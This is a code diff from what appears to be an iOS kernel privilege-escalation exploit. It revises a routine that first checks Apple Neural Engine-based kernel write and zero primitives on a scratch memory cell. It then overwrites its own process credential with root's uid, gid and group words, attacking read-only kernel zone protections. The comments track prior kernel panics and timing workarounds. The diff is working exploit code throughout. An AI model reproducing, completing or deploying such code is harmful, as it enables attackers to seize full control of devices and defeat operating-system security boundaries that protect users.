@@ -264,46 +264,68 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
           return;
       }
 
-      // === RO-zone write experiment (post-18:08-panic, no thread_ro redirect) ===
-      // Previous panic: t_ro was pointed at a forged copy in writable scratch,
-      // so get_thread_ro()'s zone_require_ro() panicked. This build never
-      // touches a pointer. It only probes whether the ANE zero64/write64
-      // model store can modify an SPTM read-only zone page (the ucred zone).
+      // === RO-zone write experiment v2 (post-18:08-panic, no thread_ro redirect) ===
+      // v1 aborted in its writable-scratch self-test. Cause: the two-map ANE
+      // plan (redirect geometry, pairCount 2) only exposes a store after the
+      // measured 1.2 s visibility window, and v1 read the cell back right
+      // away. The wrappers now wait for that window, including the flush of
+      // the zero-redirect fake procedure before the first zero load.
       uint64_t w18 = 0, w20 = 0, w28 = 0, w68 = 0, w70 = 0;
       RootReadBytes(ownCred + 0x18, &w18, 8);
       RootReadBytes(ownCred + 0x20, &w20, 8);
       RootReadBytes(ownCred + 0x28, &w28, 8);
       RootReadBytes(ownCred + 0x68, &w68, 8);
       RootReadBytes(ownCred + 0x70, &w70, 8);
-      emit([NSString stringWithFormat:@"own cred words 18=%#llx 20=%#llx 28=%#llx 68=%#llx 70=%#llx", w18, w20, w28, w68, w70]);
       uint64_t r18 = 0, r20 = 0, r28 = 0, r68 = 0, r70 = 0;
       RootReadBytes(rootCred + 0x18, &r18, 8);
       RootReadBytes(rootCred + 0x20, &r20, 8);
       RootReadBytes(rootCred + 0x28, &r28, 8);
       RootReadBytes(rootCred + 0x68, &r68, 8);
       RootReadBytes(rootCred + 0x70, &r70, 8);
-      emit([NSString stringWithFormat:@"root cred words 18=%#llx 20=%#llx 28=%#llx 68=%#llx 70=%#llx", r18, r20, r28, r68, r70]);
+      emit([NSString stringWithFormat:@"own 18=%#llx 20=%#llx 28=%#llx 68=%#llx 70=%#llx", w18, w20, w28, w68, w70]);
+      emit([NSString stringWithFormat:@"root 18=%#llx 20=%#llx 28=%#llx 68=%#llx 70=%#llx", r18, r20, r28, r68, r70]);
 
-      // Phase 1: prove the ANE zero64 primitive on a reserved writable cell
-      // inside the pinned scratch range (offset 0x2840 is inside the 0x40-byte
-      // reversible slot at 0x2810 that no persistent object owns).
+      // Phase 1: prove the ANE zero and write primitives on a reserved
+      // writable cell (offset 0x2840 inside the 0x40-byte reversible slot at
+      // 0x2810 that no persistent object owns).
       uint64_t cell = scratch + 0x2840ULL;
       uint64_t cellSaved = 0, cellObserved = 0, cellAfter = 0;
       RootReadBytes(cell, &cellSaved, 8);
       uint64_t marker = UINT64_C(0x1122334455667788);
       int markerWrite = krw_kwrite64(cell, marker);
       RootReadBytes(cell, &cellObserved, 8);
-      emit([NSString stringWithFormat:@"scratch marker write=%d readback=%#llx", markerWrite, cellObserved]);
-      int zeroStatus = krw_kzero64_ane(cell);
-      RootReadBytes(cell, &cellAfter, 8);
-      emit([NSString stringWithFormat:@"ane zero64 scratch status=%d after=%#llx", zeroStatus, cellAfter]);
-      krw_kwrite64(cell, cellSaved);
-      if (zeroStatus != KRWStatusOK || cellAfter != 0 || cellObserved != marker) {
-          emit(@"ANE zero64 failed on writable scratch; aborting RO-zone attempt");
+      emit([NSString stringWithFormat:@"p1 socket write=%d read=%#llx", markerWrite, cellObserved]);
+      if (markerWrite != KRWStatusOK || cellObserved != marker) {
+          emit(@"p1 socket marker write failed");
           krw_deinit();
           finish(NO);
           return;
       }
+      int zeroStatus = krw_kzero64_ane(cell);
+      NSString* zeroErr = zeroStatus == KRWStatusOK ? @"" : krw_last_error();
+      RootReadBytes(cell, &cellAfter, 8);
+      emit([NSString stringWithFormat:@"p1 ane zero status=%d after=%#llx err=%@", zeroStatus, cellAfter, zeroErr]);
+      if (zeroStatus != KRWStatusOK || cellAfter != 0) {
+          krw_kwrite64(cell, cellSaved);
+          emit(@"p1 ANE zero64 failed on writable scratch");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uint64_t pattern = UINT64_C(0xdeadbeefcafebabe);
+      int patternStatus = krw_kwrite64_ane(cell, pattern);
+      NSString* patternErr = patternStatus == KRWStatusOK ? @"" : krw_last_error();
+      uint64_t patternAfter = 0;
+      RootReadBytes(cell, &patternAfter, 8);
+      emit([NSString stringWithFormat:@"p1 ane write status=%d after=%#llx err=%@", patternStatus, patternAfter, patternErr]);
+      krw_kwrite64(cell, cellSaved);
+      if (patternStatus != KRWStatusOK || patternAfter != pattern) {
+          emit(@"p1 ANE write failed on writable scratch");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      emit(@"p1 ok");
 
       // Phase 2: clone the root credential's scalar identity words (uid/ruid/
       // svuid/groups/gid/flags — offsets 0x18..0x70) into our own ucred. These
@@ -311,23 +333,28 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       // the only writer we can try without an EL1 permission fault.
       const uint32_t scalarOffsets[] = { 0x18, 0x20, 0x28, 0x30, 0x38, 0x40, 0x48, 0x50, 0x58, 0x60, 0x68, 0x70 };
       const uint64_t rootWords[] = { r18, r20, r28, 0, 0, 0, 0, 0, 0, 0, r68, r70 };
+      size_t written = 0;
       for (size_t i = 0; i < sizeof(scalarOffsets) / sizeof(scalarOffsets[0]); ++i) {
           uint64_t word = rootWords[i];
           if (i >= 3 && i <= 9) {
-              // groups[2..9]: keep root's own value from the live root cred.
+              // groups[2..15]: keep root's own value from the live root cred.
               RootReadBytes(rootCred + scalarOffsets[i], &word, 8);
           }
-          int writeStatus = (word == 0) ? krw_kzero64_ane(ownCred + scalarOffsets[i]) : krw_kwrite64_ane(ownCred + scalarOffsets[i], word);
+          uint64_t target = ownCred + scalarOffsets[i];
+          int writeStatus = (word == 0) ? krw_kzero64_ane(target) : krw_kwrite64_ane(target, word);
+          NSString* writeErr = writeStatus == KRWStatusOK ? @"" : krw_last_error();
           uint64_t now = 0;
-          RootReadBytes(ownCred + scalarOffsets[i], &now, 8);
-          emit([NSString stringWithFormat:@"ane write cred+%#x=%#llx -> %d now=%#llx", scalarOffsets[i], word, writeStatus, now]);
+          RootReadBytes(target, &now, 8);
           if (writeStatus != KRWStatusOK || now != word) {
+              emit([NSString stringWithFormat:@"p2 fail +%#x want=%#llx status=%d now=%#llx err=%@", scalarOffsets[i], word, writeStatus, now, writeErr]);
               emit(@"RO-zone write via ANE did not stick; ucred unchanged");
               krw_deinit();
               finish(NO);
               return;
           }
+          written++;
       }
+      emit([NSString stringWithFormat:@"p2 ok ucred words=%zu", written]);
       uid_t finalUid = getuid(), finalEuid = geteuid();
       gid_t finalGid = getgid(), finalEgid = getegid();
       emit([NSString stringWithFormat:@"after ane cred patch uid=%d euid=%d gid=%d egid=%d", finalUid, finalEuid, finalGid, finalEgid]);
